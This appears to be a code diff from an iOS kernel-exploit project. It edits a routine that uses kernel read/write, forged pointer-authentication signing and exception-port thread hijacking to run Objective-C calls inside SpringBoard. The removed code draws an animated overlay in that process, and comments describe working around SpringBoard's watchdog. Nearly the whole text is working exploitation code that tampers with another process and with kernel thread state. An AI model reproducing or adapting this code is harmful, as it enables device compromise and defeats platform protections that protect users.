-        !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend, window,
-            "setUserInteractionEnabled:", 1, 0, 0, 0, 0, NULL, logger,
-            error)) return NO;
-
-    if (!RCDuoRemotePhasePause(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive,
-            RCDuoOverlayPhasePauseSeconds, difftimeFn, runLoopFn,
-            runLoopMode, logger, error, @"phase-1")) return NO;
-
-    uint64_t pathString = 0, image = 0;
-    if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend, stringClass,
-            "stringWithUTF8String:", 1, buffer, 0, 0, 0, &pathString,
-            logger, error)) return NO;
-    if (pathString && !RCDuoRemoteMessage(
-            signer, targetThread, targetOriginalOptions, exceptionPort,
-            pending, pendingActive, objcMsgSend, imageClass,
-            "imageWithContentsOfFile:", 1, pathString, 0, 0, 0, &image,
-            logger, error)) return NO;
-    if (!image) {
-        uint64_t star = 0, configuration = 0;
-        if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-                exceptionPort, pending, pendingActive, objcMsgSend,
-                stringClass, "stringWithUTF8String:", 1,
-                buffer + offsetStar, 0, 0, 0, &star, logger, error)) return NO;
-        if (configurationClass) {
-            arguments[0] = 100;
-            arguments[1] = 0;
-            if (!RCDuoRemoteDispatch(signer, targetThread,
-                    targetOriginalOptions, exceptionPort, pending,
-                    pendingActive, difftimeFn, arguments, 2, NULL, 0, NULL,
-                    logger, error, @"symbol-size") ||
-                !RCDuoRemoteMessage(signer, targetThread,
-                    targetOriginalOptions, exceptionPort, pending,
-                    pendingActive, objcMsgSend, configurationClass,
-                    "configurationWithPointSize:", 0, 0, 0, 0, 0,
-                    &configuration, logger, error)) return NO;
-        }
-        if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-                exceptionPort, pending, pendingActive, objcMsgSend,
-                imageClass, configuration ?
-                    "systemImageNamed:withConfiguration:" :
-                    "systemImageNamed:", configuration ? 2 : 1,
-                star, configuration, 0, 0, &image, logger, error)) return NO;
-    }
-    if (!image) return NO;
-    uint64_t cgImage = 0;
-    if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend, image,
-            "CGImage", 0, 0, 0, 0, 0, &cgImage, logger, error)) return NO;
-    if (cgImage) {
-        arguments[0] = 2;
-        arguments[1] = 0;
-        if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
-                exceptionPort, pending, pendingActive, difftimeFn, arguments,
-                2, NULL, 0, NULL, logger, error, @"image-scale")) return NO;
-        uint64_t scaled = 0;
-        if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-                exceptionPort, pending, pendingActive, objcMsgSend,
-                imageClass, "imageWithCGImage:scale:orientation:", 2,
-                cgImage, 0, 0, 0, &scaled, logger, error)) return NO;
-        if (scaled) image = scaled;
-    }
-    uint64_t imageView = 0, layer = 0;
-    if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend,
-            imageViewClass, "alloc", 0, 0, 0, 0, 0, &imageView, logger,
-            error) ||
-        !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend, imageView,
-            "initWithImage:", 1, image, 0, 0, 0, &imageView, logger,
-            error) || !imageView ||
-        !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend, window,
-            "addSubview:", 1, imageView, 0, 0, 0, NULL, logger, error) ||
-        !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend, imageView,
-            "layer", 0, 0, 0, 0, 0, &layer, logger, error)) return NO;
-
-    uint64_t keyX = 0, keyY = 0, animationX = 0;
-    uint64_t number50 = 0, number325 = 0;
-    if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend, stringClass,
-            "stringWithUTF8String:", 1, buffer + offsetKeyX, 0, 0, 0,
-            &keyX, logger, error) ||
-        !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend, stringClass,
-            "stringWithUTF8String:", 1, buffer + offsetKeyY, 0, 0, 0,
-            &keyY, logger, error) ||
-        !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend,
-            animationClass, "animationWithKeyPath:", 1, keyX, 0, 0, 0,
-            &animationX, logger, error) ||
-        !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend, numberClass,
-            "numberWithInt:", 1, 50, 0, 0, 0, &number50, logger, error))
-        return NO;
-    if (animationX && number50 && !RCDuoRemoteMessage(
-            signer, targetThread, targetOriginalOptions, exceptionPort,
-            pending, pendingActive, objcMsgSend, animationX,
-            "setFromValue:", 1, number50, 0, 0, 0, NULL, logger, error))
-        return NO;
-    if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend, numberClass,
-            "numberWithInt:", 1, 325, 0, 0, 0, &number325, logger, error))
-        return NO;
-
-    if (!RCDuoRemotePhasePause(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive,
-            RCDuoOverlayPhasePauseSeconds, difftimeFn, runLoopFn,
-            runLoopMode, logger, error, @"phase-2")) return NO;
-
-    if (animationX && number325 && !RCDuoRemoteMessage(
-            signer, targetThread, targetOriginalOptions, exceptionPort,
-            pending, pendingActive, objcMsgSend, animationX, "setToValue:",
-            1, number325, 0, 0, 0, NULL, logger, error)) return NO;
-    arguments[0] = buffer + offsetDurationX;
-    if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, atofFn, arguments, 1,
-            NULL, 0, NULL, logger, error, @"duration-x") ||
-        (animationX && !RCDuoRemoteMessage(signer, targetThread,
-            targetOriginalOptions, exceptionPort, pending, pendingActive,
-            objcMsgSend, animationX, "setDuration:", 0, 0, 0, 0, 0, NULL,
-            logger, error))) return NO;
-    arguments[0] = 1000000000;
-    arguments[1] = 0;
-    if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, difftimeFn, arguments, 2,
-            NULL, 0, NULL, logger, error, @"repeat-duration-x") ||
-        (animationX && !RCDuoRemoteMessage(signer, targetThread,
-            targetOriginalOptions, exceptionPort, pending, pendingActive,
-            objcMsgSend, animationX, "setRepeatDuration:", 0, 0, 0, 0, 0,
-            NULL, logger, error)) ||
-        (animationX && !RCDuoRemoteMessage(signer, targetThread,
-            targetOriginalOptions, exceptionPort, pending, pendingActive,
-            objcMsgSend, animationX, "setAutoreverses:", 1, 1, 0, 0, 0,
-            NULL, logger, error))) return NO;
-
-    uint64_t timing = 0;
-    if (timingClass && linearName && !RCDuoRemoteMessage(
-            signer, targetThread, targetOriginalOptions, exceptionPort,
-            pending, pendingActive, objcMsgSend, timingClass,
-            "functionWithName:", 1, linearName, 0, 0, 0, &timing, logger,
-            error)) return NO;
-    if (animationX && timing && !RCDuoRemoteMessage(
-            signer, targetThread, targetOriginalOptions, exceptionPort,
-            pending, pendingActive, objcMsgSend, animationX,
-            "setTimingFunction:", 1, timing, 0, 0, 0, NULL, logger,
-            error)) return NO;
-
-    /* The remaining phase performs enough exception round trips to exceed
-     * SpringBoard's watchdog window on a busy device. Service its main run
-     * loop once here while the overlay is still hidden. */
-    if (!RCDuoRemotePhasePause(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, 1, difftimeFn, runLoopFn,
-            runLoopMode, logger, error, @"phase-3-checkin")) return NO;
-
-    uint64_t keyBX = 0, keyBY = 0, animationY = 0, number617 = 0;
-    if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend, stringClass,
-            "stringWithUTF8String:", 1, buffer + offsetKeyBX, 0, 0, 0,
-            &keyBX, logger, error) ||
-        !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend,
-            animationClass, "animationWithKeyPath:", 1, keyY, 0, 0, 0,
-            &animationY, logger, error)) return NO;
-    if (animationY && number50 && !RCDuoRemoteMessage(
-            signer, targetThread, targetOriginalOptions, exceptionPort,
-            pending, pendingActive, objcMsgSend, animationY,
-            "setFromValue:", 1, number50, 0, 0, 0, NULL, logger, error))
-        return NO;
-    if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend, numberClass,
-            "numberWithInt:", 1, 617, 0, 0, 0, &number617, logger, error))
-        return NO;
-    if (animationY && number617 && !RCDuoRemoteMessage(
-            signer, targetThread, targetOriginalOptions, exceptionPort,
-            pending, pendingActive, objcMsgSend, animationY, "setToValue:",
-            1, number617, 0, 0, 0, NULL, logger, error)) return NO;
-    arguments[0] = buffer + offsetDurationY;
-    if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, atofFn, arguments, 1,
-            NULL, 0, NULL, logger, error, @"duration-y") ||
-        (animationY && !RCDuoRemoteMessage(signer, targetThread,
-            targetOriginalOptions, exceptionPort, pending, pendingActive,
-            objcMsgSend, animationY, "setDuration:", 0, 0, 0, 0, 0, NULL,
-            logger, error))) return NO;
-    arguments[0] = 1000000000;
-    arguments[1] = 0;
-    if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, difftimeFn, arguments, 2,
-            NULL, 0, NULL, logger, error, @"repeat-duration-y") ||
-        (animationY && !RCDuoRemoteMessage(signer, targetThread,
-            targetOriginalOptions, exceptionPort, pending, pendingActive,
-            objcMsgSend, animationY, "setRepeatDuration:", 0, 0, 0, 0, 0,
-            NULL, logger, error)) ||
-        (animationY && !RCDuoRemoteMessage(signer, targetThread,
-            targetOriginalOptions, exceptionPort, pending, pendingActive,
-            objcMsgSend, animationY, "setAutoreverses:", 1, 1, 0, 0, 0,
-            NULL, logger, error))) return NO;
-    if (animationY && timing && !RCDuoRemoteMessage(
-            signer, targetThread, targetOriginalOptions, exceptionPort,
-            pending, pendingActive, objcMsgSend, animationY,
-            "setTimingFunction:", 1, timing, 0, 0, 0, NULL, logger,
-            error)) return NO;
-    if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend, stringClass,
-            "stringWithUTF8String:", 1, buffer + offsetKeyBY, 0, 0, 0,
-            &keyBY, logger, error)) return NO;
-    if (layer && animationX && keyBX && !RCDuoRemoteMessage(
-            signer, targetThread, targetOriginalOptions, exceptionPort,
-            pending, pendingActive, objcMsgSend, layer,
-            "addAnimation:forKey:", 2, animationX, keyBX, 0, 0, NULL,
-            logger, error)) return NO;
-    if (layer && animationY && keyBY && !RCDuoRemoteMessage(
-            signer, targetThread, targetOriginalOptions, exceptionPort,
-            pending, pendingActive, objcMsgSend, layer,
-            "addAnimation:forKey:", 2, animationY, keyBY, 0, 0, NULL,
-            logger, error)) return NO;
-    if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
-            exceptionPort, pending, pendingActive, objcMsgSend, window,
-            "setHidden:", 1, 0, 0, 0, 0, NULL, logger, error)) return NO;
-    /* Do not enter another nested SpringBoard run loop after unhiding the
-     * window.  Restore the captured outer main-loop state immediately; that
-     * loop performs the normal CoreAnimation commit without keeping the
-     * watchdog dependency on this app alive. */
     RCLog(logger,
-        @"RC DUO CALL overlay=PASS window=0x%016llx image_view=0x%016llx restore=outer-run-loop",
-        window, imageView);
+        @"RC DUO CALL overlay=PASS window=0x%016llx color=indigo",
+        window);
     return YES;
 }
-
 static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
                                NSError **error) {
     if (gRCDuoWorkerIOQuarantined) {
@@ -2672,18 +1998,15 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
     BOOL success = NO;
 
     RCLog(logger, @"RC DUO BEGIN slide=0x%016llx", info.kernelSlide);
-    pid_t springBoardPID = RCTargetPIDFromArguments();
+    pid_t springBoardPID = -1;
     if (!RCReadSessionBegin(&operationError,
                             @"remote-call discovery")) goto cleanup;
     readSessionOpen = YES;
     if (!RCResolveProcByPID(getpid(), info.kernelSlide, &selfProc,
                             &operationError)) goto cleanup;
-    if (springBoardPID > 1) {
-        if (!RCResolveProcByPID(springBoardPID, info.kernelSlide,
-                                &targetProc, &operationError)) goto cleanup;
-    } else if (!RCResolveProcByName("SpringBoard", info.kernelSlide,
-                                    &targetProc, &springBoardPID,
-                                    &operationError)) {
+    if (!RCResolveProcByName("SpringBoard", info.kernelSlide,
+                             &targetProc, &springBoardPID,
+                             &operationError)) {
         goto cleanup;
     }
     if (!RCDemoResolveTaskForProc(selfProc, &selfTask, &taskReason) ||
@@ -2908,20 +2231,6 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
           @"RC DUO PAC prepared thread=0x%016llx cooperative=1 self_slide=0x%08x target_slide=0x%08x target_getpid=0x%016llx",
           pacSigner.kernelThread, selfSharedCacheSlide,
           targetSharedCacheSlide, targetGetpid);
-    if ([NSProcessInfo.processInfo.arguments
-            containsObject:@"--rc-worker-getpid-preflight"]) {
-        uint64_t signedPC = 0, signedLR = 0;
-        if (!RCExecutePACSigner(&pacSigner,
-                targetGetpid,
-                UINT64_C(0x7481000000000000),
-                UINT64_C(0x401), UINT64_C(0x77d3000000000000),
-                &signedPC, &signedLR, &operationError)) goto cleanup;
-        RCLog(logger,
-              @"RC DUO TARGET_PREFLIGHT pass=1 signed_pc=0x%016llx signed_lr=0x%016llx springboard_mutated=0",
-              signedPC, signedLR);
-        success = YES;
-        goto cleanup;
-    }
 
     /* ForceQuit's session model disables cross-task pointer authentication
      * before the first exception. On this exact arm64e.x1 kernel, both state
@@ -3435,14 +2744,6 @@ cleanup:
                   @"RC DUO CLEANUP guard_restore_failed=1 reboot_required=1");
         }
     }
-    if (pacSigner.optionsMarked && !targetParked) {
-        if (RCWrite64(pacSigner.kernelThread + o->thread_options,
-                      pacSigner.originalOptions, NULL,
-                      @"cleanup PAC helper options")) {
-            pacSigner.optionsMarked = NO;
-        }
-    }
-
     BOOL helperReleaseSafe = postTargetQuiesced;
     if (!targetParked && !helperReleaseSafe &&
         (MACH_PORT_VALID(dummyThreadMach) ||
@@ -3464,7 +2765,7 @@ cleanup:
         }
     }
     if (MACH_PORT_VALID(pacSigner.thread)) {
-        if (helperReleaseSafe && !pacSigner.optionsMarked) {
+        if (helperReleaseSafe) {
             RCDestroyPACSigner(&pacSigner);
         } else {
             gRCDuoWorkerIOQuarantined = YES;
